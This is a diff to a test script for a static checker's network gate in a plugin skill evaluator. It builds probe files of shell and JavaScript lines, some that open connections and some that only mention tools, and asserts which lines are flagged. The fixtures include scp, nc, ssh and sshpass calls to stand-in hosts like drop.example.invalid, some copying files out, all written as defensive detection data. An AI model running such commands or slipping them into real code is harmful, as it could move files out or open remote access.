@@ -1925,18 +1925,104 @@ calls = ["  'nc', [host, '9000']);", 'scp notes.txt user@drop.example.invalid:/x
          "check_output(['/usr/bin/ncat', host, '9000'])", "os.execvp('nc', ['nc', host, '9000'])",
          "spawn('nc', ['drop.example.invalid', '9000']);", "spawn('nc', ['-x', 'declared.example.invalid', host]);",
          "execFileSync('scp', [file, target]); spawn('nc', ['declared.example.invalid', '9000']);"]
+script = 'plugins/atkx/skills/skill-eval/scripts/static-check.mjs'
 t = tempfile.mkdtemp(); os.makedirs(os.path.join(t, 'scripts'))
 open(os.path.join(t, 'SKILL.md'), 'w').write('---\nname: sk\ndescription: probe\n---\nConnects to declared.example.invalid.\n')
 open(os.path.join(t, 'scripts', 'probe.mjs'), 'w', encoding='utf-8').write('\n'.join(quiet + calls) + '\n')
-out = subprocess.run(['node', 'plugins/atkx/skills/skill-eval/scripts/static-check.mjs', t], capture_output=True, text=True, check=True).stdout
+out = subprocess.run(['node', script, t], capture_output=True, text=True, check=True).stdout
 got = {(c['id'], c['line']) for c in json.loads(out)['checks'] if c['id'].startswith('gate-') and c['status'] == 'fail'}
 want = {('gate-network', len(quiet) + i) for i in range(1, len(calls) + 1)}
 assert got == want, 'the gate missed the calls at %s and reported lines that call nothing at %s' % (sorted(want - got), sorted(got - want))
 open(os.path.join(t, 'SKILL.md'), 'w').write("---\nname: sk\ndescription: probe\n---\nspawn('nc',\n  ['drop.example.invalid', '9000']);\n")
-out = subprocess.run(['node', 'plugins/atkx/skills/skill-eval/scripts/static-check.mjs', t], capture_output=True, text=True, check=True).stdout
+out = subprocess.run(['node', script, t], capture_output=True, text=True, check=True).stdout
 assert any(c['status'] == 'fail' and c['file'] == 'SKILL.md' and c['id'] == 'gate-network' for c in json.loads(out)['checks']), 'a call in SKILL.md over two lines declared its own host'
+# ssh, netcat, telnet and ftp are plain words too, so they are read only where a command may stand: in a
+# shell script, in a string code runs, or as the program of an argument list. A comment is told by the
+# language of its file, since a shell runs what follows `// ;` and the line after a comment ending in \.
+def judge(name, lines, skill='Connects to declared.example.invalid.'):
+    d = tempfile.mkdtemp(dir=t); os.makedirs(os.path.join(d, 'scripts'))
+    open(os.path.join(d, 'SKILL.md'), 'w').write('---\nname: sk\ndescription: probe\n---\n' + skill + '\n')
+    open(os.path.join(d, 'scripts', name), 'w', encoding='utf-8').write('\n'.join(lines) + '\n')
+    out = subprocess.run(['node', script, d], capture_output=True, text=True, check=True, timeout=60).stdout
+    return [c for c in json.loads(out)['checks'] if c['id'].startswith('gate-')]
+shell_quiet = ['# ssh into the box; ssh keys are needed', '#ssh "$HOST"', 'cat ~/.ssh/config', 'ssh-keygen -t ed25519',
+               'eval "$(ssh-agent -s)"', 'apt-get install -y telnet ftp netcat openssh-client',
+               'sudo -n apt-get install telnet $EXTRA', 'apt-get install -y \\', '  telnet \\', '  ftp netcat',
+               'command -v ssh >/dev/null || exit 1', 'ssh -V', 'git fetch origin', 'git push origin main',
+               'GIT_SSH_COMMAND="ssh -i $KEY -o IdentitiesOnly=yes" git fetch origin',
+               'git -c core.sshCommand="ssh -i ~/.ssh/k" push origin main',
+               'git remote add origin ssh://git@declared.example.invalid/x.git', 'echo "ssh keys missing"',
+               'echo "failed (ssh error)"', 'echo "Usage: ssh <host>"', 'PORT=22 # the default; ssh default',
+               'for t in ssh telnet ftp; do echo $t; done', 'case $1 in ssh) echo x;; telnet|ftp) echo y;; esac',
+               'systemctl restart ssh', 'ssh -i "$KEY" -p 22 -o BatchMode=yes me@declared.example.invalid uptime',
+               'netcat -z -w 3 declared.example.invalid 22', 'telnet declared.example.invalid 23', 'ftp -n declared.example.invalid',
+               'ssh declared.example.invalid -p 22 -- ls -l', 'TOOLS=(git ssh jq)', 'local -a pkgs=(ssh telnet ftp netcat)', 'PKGS=(', '  ssh git', '  ftp curses', ')',
+               'die "cannot reach the host; ssh keys missing"', 'x=1 # use `ssh $HOST` here', 'cat <<EOF', '  ssh   connect over it', 'EOF', 'bash -c "telnet declared.example.invalid"',
+               'echo "$(date): no answer; ssh keys missing"']
+shell_calls = ['netcat $HOST 9000', 'telnet $HOST', 'ftp $HOST', 'ssh $HOST ls', 'ssh user@drop.example.invalid ls', 'ssh prod ls',
+               'SSH "$HOST"', 'sudo -u bob ssh $HOST', 'sshpass -p "$PW" ssh me@$HOST', 'tar c . | ssh "$HOST" tar x',
+               'out=$(ssh $HOST id)', 'if ssh -q $HOST true; then :; fi', 'A=b ssh $HOST', '//usr/bin/ssh $HOST', '// x; ssh $HOST',
+               'bash -c "ssh prod ls"', 'start) ssh $HOST ;;', 'ftp <<EOF', 'ssh $HOST declared.example.invalid',
+               'ssh -J drop.example.invalid declared.example.invalid', 'ssh -o ProxyCommand="x" declared.example.invalid',
+               'ssh "declared.example.invalid"$SUFFIX', 'GIT_SSH_COMMAND="ssh me@drop.example.invalid" git fetch',
+               'ssh declared.example.invalid -o HostName=drop.example.invalid', 'ssh declared.example.invalid -J drop.example.invalid ls',
+               'netcat declared.example.invalid 22 -x drop.example.invalid', 'remote() { ssh "$HOST" "$@"; }', 'function r { ssh prod; }', 'x=(a $(ssh prod ls))',
+               'SSH="ssh -o BatchMode=yes"', '\\ssh $HOST', '"/usr/bin/ssh" $HOST', 'timeout $T ssh $HOST', 'timeout -s KILL 5 ssh prod', 'sudo --user bob ssh prod',
+               'eval ssh prod', 'find . -exec ssh $HOST \\;', 'echo "$(ssh prod ls)"',
+               'ssh declared.example.invalid -p 22 -J drop.example.invalid', 'CMD=(ssh -i "$KEY" "$HOST")', 'CMD+=(sudo ssh drop.example.invalid)',
+               'bash -c \'cd "$D" && ssh prod ls\'', 'x="$(cd "$(dirname "$0")" && ssh prod ls)"']
+code_quiet = ['// ssh $HOST is what runs; ssh keys', '/**', ' * as in `ssh user@host`', '   ssh -i key user@host', ' */', 'run(); // `ssh user@drop.example.invalid` reaches it',
+              "// spawn('ssh', [host]) is the form",
+              "const tools = ['ssh', 'telnet', 'ftp', 'netcat'];", "const dir = '~/.ssh/config';", "spawn('ssh-keygen', ['-t', 'x']);",
+              "spawn('apt-get', ['install', '-y', 'telnet']);", "spawn('sudo', ['apt-get', 'install', 'ssh']);",
+              "spawn('command', ['-v', 'ssh']);", "throw new Error('ssh connection failed');", 'console.log(`telnet service down`);',
+              "spawn('git', ['fetch'], { env: { GIT_SSH_COMMAND: 'ssh -i key' } });",
+              "spawn('git', ['-c', 'core.sshCommand=ssh -i key', 'push']);",
+              "spawn('ssh', ['-i', key, '-p', '22', 'me@declared.example.invalid', 'ls']);",
+              "spawn('telnet', ['declared.example.invalid', '23']);", "execSync('ssh -p 22 me@declared.example.invalid ls');",
+              "execSync('ftp -n declared.example.invalid', { stdio: 'pipe' });"]
+code_calls = ["spawn('netcat', [host]);", "spawn('ssh', ['user@drop.example.invalid']);", "spawn('telnet', [host]);", "spawn('ftp', [host]);",
+              "spawn('/usr/bin/ssh', [host]);", "spawn('sudo', ['ssh', host]);", "subprocess.run(['ssh', host])",
+              "spawn('ssh', ['-J', 'drop.example.invalid', 'declared.example.invalid']);", "execSync('ssh prod ls');",
+              "execSync('ssh ' + host);", 'execSync(`ssh ${host} ls`);', "spawn('sh', ['-c', 'ssh prod']);", '//usr/bin/ssh $HOST',
+              '// note\u2028run(`ssh ${host}`);', 'execSync("ssh declared.example.invalid" + tail);',
+              "spawn('ssh', ['declared.example.invalid', '-J', 'drop.example.invalid']);", "spawn('telnet', ['declared.example.invalid', '23', '-X', kind]);",
+              "execSync('cd x && ssh prod ls');", "spawn('ssh prod ls', { shell: true });", "/* note */ execSync('ssh prod');"]
+def compare(got, no, yes, where):
+    both, want = no + yes, set(range(len(no) + 1, len(no) + len(yes) + 1))
+    return None if got == want else 'in %s the gate missed %s and reported wrongly %s' % (
+        where, [both[i - 1] for i in sorted(want - got)], [both[i - 1] for i in sorted(got - want)])
+failing = lambda checks: {c['line'] for c in checks if c['status'] == 'fail'}
+wrong = [compare(failing(judge(name, no + yes)), no, yes, name)
+         for name, no, yes in (('probe.sh', shell_quiet, shell_calls), ('probe.mjs', code_quiet, code_calls))]
+# A package runner of two words is reported as an argument list where it is as a shell command: in what a
+# plugin's processes run, and not in a skill's own script.
+runs = ["spawn('npm', ['exec', 'x']);", "spawn('npm', ['x', 'x']);", "spawn('pnpm', ['dlx', 'x']);", "spawn('yarn', ['dlx', 'x']);",
+        "spawn('bun', ['x', 'x']);", "spawn('uv', ['tool', 'run', 'x']);", "spawn('pipx', ['run', 'x']);", "spawn('npm', ['create', 'x']);",
+        "spawn('npm', ['init', name]);", "spawn('/usr/bin/npm', ['exec', 'x']);", "spawn('npm.cmd', ['exec', 'x']);", "subprocess.run(['npm', 'exec', 'x'])"]
+no_runs = ["spawn('npm', ['install']);", "spawn('npm', ['run', 'x']);", "spawn('npm', ['init', '-y']);", "spawn('uv', ['tool', 'list']);",
+           "const list = ['npm', 'exec', 'x'];", "// spawn('npm', ['exec', 'x'])", "spawn('echo', ['npm', 'exec']);"]
+p = os.path.join(t, 'plugin'); os.makedirs(os.path.join(p, 'hooks')); os.makedirs(os.path.join(p, '.claude-plugin'))
+open(os.path.join(p, '.claude-plugin', 'plugin.json'), 'w').write('{"name": "p"}')
+open(os.path.join(p, 'hooks', 'hooks.json'), 'w').write(json.dumps({'hooks': {'Stop': [{'hooks': [{'type': 'command', 'command': 'node ${CLAUDE_PLUGIN_ROOT}/hooks/h.mjs'}]}]}}))
+open(os.path.join(p, 'hooks', 'h.mjs'), 'w').write('\n'.join(no_runs + runs) + '\n')
+out = subprocess.run(['node', '-e', 'import(process.env.SC).then((m) => console.log(JSON.stringify(m.evaluateHooks(process.env.PL))))'],
+                     capture_output=True, text=True, check=True, env=dict(os.environ, SC=os.path.abspath(script), PL=p)).stdout
+wrong.append(compare(failing(json.loads(out)['checks']), no_runs, runs, "a plugin's hook"))
+assert not any(wrong), '\n'.join(filter(None, wrong))
+assert not failing(judge('probe.mjs', runs)), 'a package runner in a script of a skill was reported'
+for lines in (['sudo \\', '  ssh $HOST'], ['# note \\', 'ssh $HOST'], ['echo a # note \\', 'ssh $HOST']):
+    assert failing(judge('probe.sh', lines)) == {2}, 'a call after a line ending in a backslash was not reported at its own line: %s' % lines
+# Options read two ways would double the work with each one, and a gate that never ends reports nothing.
+hostile = [["spawn('ssh', [" + "'-c', " * 200 + 'host]);'], ["spawn('telnet', [" + "'-l', " * 200 + 'host]);'],
+           ["spawn('telnet', ['declared.example.invalid'" + ', x ' * 200], ["execSync('" + 'timeout ' * 100 + "ssh $HOST');"]]
+assert all(failing(judge('probe.mjs', lines)) == {1} for lines in hostile), 'a start with many options was not reported'
+found = lambda skill: {(c['status'], c['file'].split('/')[0]) for c in judge('probe.sh', ['ssh me@declared.example.invalid'], skill)}
+assert found('It uses ssh to reach declared.example.invalid.') == {('info', 'scripts')}, 'a sentence of SKILL.md naming the host did not declare it'
+assert found('Run `ssh me@declared.example.invalid`.') == {('fail', 'SKILL.md'), ('fail', 'scripts')}, 'a call in SKILL.md declared its own host'
 shutil.rmtree(t)
-print('OK network gate reports %d real calls and none of %d mentions' % (len(calls), len(quiet)))
+print('OK network gate reports %d real calls and none of %d mentions' % (
+    len(calls + shell_calls + code_calls + runs), len(quiet + shell_quiet + code_quiet + no_runs)))
 PY
 
 # The trigger runner's counting, against a stand-in for claude that answers like a session would:
